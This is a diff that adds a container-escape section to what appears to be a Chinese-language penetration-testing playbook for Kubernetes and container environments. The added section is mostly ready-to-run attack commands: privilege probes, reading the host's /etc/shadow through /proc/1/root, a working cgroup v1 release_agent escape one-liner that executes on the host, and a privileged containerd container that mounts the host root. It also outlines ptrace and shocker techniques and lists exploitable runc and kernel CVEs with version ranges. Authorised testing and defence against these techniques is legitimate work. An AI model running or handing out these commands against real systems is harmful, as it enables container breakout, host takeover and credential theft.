@@ -228,6 +228,62 @@ curl -sk -H "Authorization: Bearer $SA_TOKEN" -H 'Content-Type: application/json
 | `etcdctl` | etcd 读取与 `snapshot save` |
 | `websocat` | `/exec` 的 websocket 通道 |
 
+### 补充：offensive-container-escape 的可执行细节
+
+**两条 30 秒判「是不是特权」的活探针**（比读 CapEff 更直接）：
+
+```bash
+ip link add dummy0 type dummy 2>/dev/null && echo "PRIV (NET_ADMIN)" && ip link del dummy0
+mount -t tmpfs none /tmp/test 2>/dev/null && echo "PRIV (SYS_ADMIN)" && umount /tmp/test
+```
+
+**能力解码与危险位**：
+
+```bash
+cat /proc/1/status | grep CapEff            # 例 0000003fffffffff
+capsh --decode=0000003fffffffff             # 解成名字清单
+cat /proc/self/status | grep -E 'CapEff|CapPrm'; capsh --print
+```
+
+看位不看整数值：`CAP_SYS_ADMIN`（挂载/cgroup/命名空间）、`CAP_SYS_PTRACE`（跨命名空间注入）、`CAP_NET_ADMIN`（抓包/ARP）、`CAP_DAC_OVERRIDE`、`CAP_SYS_RAWIO`（`/dev/mem`）、`CAP_SYS_MODULE`、`CAP_MKNOD`。
+
+**隔离检查（哪一层破了就从哪层走）**
+
+```bash
+ls -la /proc/1/ns/ | awk '{print $NF}'      # 与 /proc/self/ns/ 的 inode 相同 = 共享该命名空间
+cat /proc/1/mountinfo | grep -E '/dev/sd|/dev/nvme|hostPath'; findmnt
+cat /proc/1/root/etc/shadow                 # hostPID 共享时可直接读宿主根
+ps aux | head -20                           # 看到宿主的 systemd/kubelet = PID 命名空间共享
+```
+
+**CAP_SYS_PTRACE 的跨层注入**：共享 PID 命名空间后 `ptrace(PTRACE_ATTACH, 1, 0, 0)` 附到宿主 1 号进程，再 POKETEXT 写代码；等价轻量做法是先读 `/proc/1/root/` 拿宿主文件。
+
+**CAP_DAC_READ_SEARCH → shocker（`open_by_handle_at`）**：容器内用挂载点 fd 暴力枚举 inode handle 打开宿主 `/etc/shadow`，绕开路径与权限检查；只在有这个能力且内核未修时成立。
+
+**cgroup 逃逸先判版本**：`stat -fc %T /sys/fs/cgroup/` → `cgroup2fs` = v2（**没有 release_agent**，这条路直接死）；`tmpfs` = v1。v1 一行版：
+
+```bash
+d=$(dirname $(ls -x /s*/fs/c*/*/r* 2>/dev/null | head -n1)); mkdir -p $d/w; echo 1 > $d/w/notify_on_release
+t=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab); echo "$t/c" > $d/release_agent
+printf '#!/bin/sh\nid>/o\n' > /c; chmod +x /c; sh -c "echo 0 > $d/w/cgroup.procs"; sleep 1; cat /o
+```
+
+**containerd 侧（docker.sock 之外的第二条路）**
+
+```bash
+ctr -a /run/containerd/containerd.sock containers list
+ctr -a /run/containerd/containerd.sock run --privileged --net-host \
+  --mount type=bind,src=/,dst=/mnt/host,options=rbind docker.io/library/alpine:latest esc /bin/sh
+```
+
+**运行时 CVE 面（先打版本号）**：`runc --version`；CVE-2019-5736（runc <1.0.0-rc6，覆写 `/proc/self/exe`）、CVE-2024-21626 Leaky Vessels（runc ≤1.1.11，`WORKDIR /proc/self/fd/8` 拿到宿主 fd）、CVE-2020-15257（containerd-shim + hostNetwork）。内核侧：DirtyPipe CVE-2022-0847（5.8–5.16.10，**容器内改宿主 `/etc/passwd` 因为 page cache 共享**）、CVE-2023-32233 nftables（<6.4）、CVE-2021-3493 overlayfs（Ubuntu）、CVE-2016-5195 DirtyCow。
+
+**沙箱面**：`cat /proc/1/status | grep Seccomp`（0 关 / 1 严 / 2 filter）、`cat /proc/1/attr/current`（`unconfined` = 无 AppArmor）；两者都松且有 `CAP_SYS_MODULE` 时可 `insmod` 自编模块。
+
+**自动化工具**：`./cdk evaluate`（零依赖单文件，先在容器里跑这个）、`./amicontained`（打印 runtime/capabilities）、`deepce.sh`（有出网时拉取）。
+
+**写报告时给检测侧留一条**：Falco 规则「容器内写 `notify_on_release`」= CRITICAL 告警；同理 `--privileged`、`hostPID`、挂 `/var/run/docker.sock` 都是审计项——你走哪条，报告里就点明对应的检测点缺失。
+
 ## 四、升级路径
 | 拿到什么 | 下一步 | 交给谁 |
 |---|---|---|
